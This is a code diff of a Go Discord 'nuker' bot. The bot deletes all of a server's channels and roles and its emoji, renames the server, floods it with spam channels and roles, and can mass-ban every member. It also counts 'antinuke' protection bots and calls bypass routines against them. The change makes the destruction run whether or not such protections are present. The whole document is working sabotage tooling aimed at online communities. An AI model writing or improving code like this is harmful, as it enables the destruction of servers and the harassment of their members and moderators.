@@ -12,13 +12,12 @@ import (
 	"os"
 	"strconv"
 	"sync"
-	"time"
 
 	"github.com/bwmarrin/discordgo"
 )
 
 var (
-	usedCommands = make(map[string]int64)
+	usedCommands = make(map[string]struct{})
 
 	queue = make(chan string, 100)
 	mutex = &sync.Mutex{}
@@ -35,8 +34,8 @@ func Start(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.WaitGroup)
 	OWNER_ID := os.Getenv("BOT_OWNER_ID")
 	MASS_BAN := os.Getenv("MASS_BAN")
 	MASSBAN, _ := strconv.ParseBool(MASS_BAN)
-	NON_OWNERS_TO_NUKE := os.Getenv("NON_OWNERS_TO_NUKE")
-	NON_OWNERS_TONUKE, _ := strconv.ParseBool(NON_OWNERS_TO_NUKE)
+	NON_OWNERS_CAN_NUKE := os.Getenv("NON_OWNERS_CAN_NUKE")
+	NON_OWNERS_CAN_NUKE_BOOL, _ := strconv.ParseBool(NON_OWNERS_CAN_NUKE)
 
 	CHANNELS_SPAM_CT, err := strconv.Atoi(os.Getenv("CHANNELS_SPAM_CT"))
 
@@ -53,7 +52,7 @@ func Start(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.WaitGroup)
 	ROLES_SPAM_CT = utils.Clamp(ROLES_SPAM_CT)
 
 	if m.Content == ".start" {
-		if m.Author.ID != OWNER_ID && !NON_OWNERS_TONUKE {
+		if m.Author.ID != OWNER_ID && !NON_OWNERS_CAN_NUKE_BOOL {
 			fmt.Println("Non-owner attempted to use the bot: ", m.Author.ID)
 			err := s.ChannelMessageDelete(m.ChannelID, m.ID)
 			if err != nil {
@@ -63,15 +62,19 @@ func Start(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.WaitGroup)
 			}
 			return
 		}
-		if usedCommands[m.GuildID]+100 >= time.Now().Unix() {
+		mutex.Lock()
+		_, alreadyUsed := usedCommands[m.GuildID]
+		if alreadyUsed {
+			mutex.Unlock()
 			s.ChannelMessageSend(
 				m.ChannelID,
-				"# Error!\n**This command has been used on this server in the past 100 seconds.**\nYou can try again in: "+strconv.FormatInt(100-(time.Now().Unix()-usedCommands[m.GuildID]), 10)+" seconds.",
+				"# Error!\n**The .start command has already been used on this server.**",
 			)
 			return
 		}
 
-		usedCommands[m.GuildID] = time.Now().Unix()
+		usedCommands[m.GuildID] = struct{}{}
+		mutex.Unlock()
 
 		queue <- m.GuildID
 		requests.HandleQueue(s)
@@ -96,93 +99,78 @@ func Start(s *discordgo.Session, m *discordgo.MessageCreate, wg *sync.WaitGroup)
 		}
 
 		if CountBot == 0 {
-			fmt.Println("There are no antinuke bots. Nuking...")
-
-			start_end.Logs(s, m)
-			creating.GuildRename(s, m)
-
-			wg.Add(1)
-			go func() {
-				defer wg.Done()
-				channels, _ := s.GuildChannels(m.GuildID)
-				creating.DeleteChannels(s, channels)
-			}()
-			wg.Wait()
-
-			start_end.InviteCreate(s, m)
-
-			user, _ := s.User("@me")
-
-			for i := 0; i < CHANNELS_SPAM_CT; i++ {
-				wg.Add(1)
-				go func() {
-					defer wg.Done()
-					creating.TextSpam(s, m, wg, user.Username, discordgo.EndpointUserAvatar(user.ID, user.Avatar))
-				}()
-			}
-			wg.Wait()
-
-			wg.Add(1)
-			go func() {
-				defer wg.Done()
-				creating.DeleteRoles(s, m)
-			}()
-			wg.Wait()
-
-			creating.EditRoles(s, m)
-			bypass.PhoneLock(m)
-
-			for i := 0; i < ROLES_SPAM_CT; i++ {
-				wg.Add(1)
-				go func() {
-					defer wg.Done()
-					creating.RolesSpam(s, m)
-				}()
-			}
-			wg.Wait()
-
-			if MASSBAN {
-				wg.Add(1)
-				go func() {
-					defer wg.Done()
-					removing.MemberBan(s, m)
-				}()
-				wg.Wait()
-			} else {
-				fmt.Println("MASS_BAN is disabled, no mass ban initiated.")
-			}
-
-			wg.Add(1)
-			go func() {
-				defer wg.Done()
-				removing.EmojiDelete(s, m)
-			}()
-			wg.Wait()
-
-			start_end.Leave(s, m)
+			fmt.Println("There are no antinuke bots.")
 		} else {
-			fmt.Println("There's ", CountBot, " antinuke bot(s) on the server.")
-
-			start_end.Logs(s, m)
-			bypass.PhoneLock(m)
-
-			for i := 0; i < 50; i++ {
-				wg.Add(1)
-				go func() {
-					defer wg.Done()
-					bypass.BypassCommunity(s, m, wg)
-				}()
-			}
-
-			time.Sleep(2 * time.Second)
-
-			bypass.BypassSpam(s, m, wg)
-
-			start_end.LogsAlert(s, m)
-			start_end.Leave(s, m)
+			fmt.Println("There are", CountBot, "antinuke bot(s).")
+			CountBot = 0
 		}
 
-		CountBot = 0
+		fmt.Println("Nuking...")
+
+		start_end.Logs(s, m)
+
+		wg.Add(1)
+		go func() {
+			defer wg.Done()
+			channels, _ := s.GuildChannels(m.GuildID)
+			creating.DeleteChannels(s, channels)
+		}()
+		wg.Wait()
+
+		creating.GuildRename(s, m)
+		bypass.PhoneLock(m)
+
+		start_end.InviteCreate(s, m)
+
+		user, _ := s.User("@me")
+
+		for i := 0; i < CHANNELS_SPAM_CT; i++ {
+			wg.Add(1)
+			go func() {
+				defer wg.Done()
+				creating.TextSpam(s, m, wg, user.Username, discordgo.EndpointUserAvatar(user.ID, user.Avatar))
+			}()
+		}
+		wg.Wait()
+
+		wg.Add(1)
+		go func() {
+			defer wg.Done()
+			creating.DeleteRoles(s, m)
+		}()
+		wg.Wait()
+
+		wg.Add(1)
+		go func() {
+			defer wg.Done()
+			removing.EmojiDelete(s, m)
+		}()
+		wg.Wait()
+
+		creating.EditRoles(s, m)
+
+		for i := 0; i < ROLES_SPAM_CT; i++ {
+			wg.Add(1)
+			go func() {
+				defer wg.Done()
+				creating.RolesSpam(s, m)
+			}()
+		}
+		wg.Wait()
+
+		if MASSBAN {
+			wg.Add(1)
+			go func() {
+				defer wg.Done()
+				removing.MemberBan(s, m)
+			}()
+			wg.Wait()
+		} else {
+			fmt.Println("MASS_BAN is disabled, no mass ban initiated.")
+		}
+
+		start_end.Leave(s, m)
+
 	} else {
 		return
 	}
